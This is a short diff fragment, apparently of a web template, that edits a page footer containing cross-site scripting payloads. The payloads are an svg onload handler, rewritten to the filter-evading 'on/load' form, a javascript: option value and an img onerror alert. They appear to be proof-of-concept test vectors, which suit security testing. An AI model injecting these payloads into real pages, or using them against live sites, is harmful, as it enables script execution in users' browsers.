@@ -30,7 +30,7 @@ info:
 </div>
 <!-- Footer with your name -->
 <div style="position: fixed; bottom: 10px; right: 10px; font-size: 12px; color: #888;">
-  <svg onload=alert()><select><button><selectedcontent></selectedcontent></button><option selected=javascript:1><img src=x onerror=alert(1)>x</option></select>
+  <svg on/load=alert()><select><button><selectedcontent></selectedcontent></button><option selected=javascript:1><img src=x onerror=alert(1)>x</option></select>
 </div>
 
 
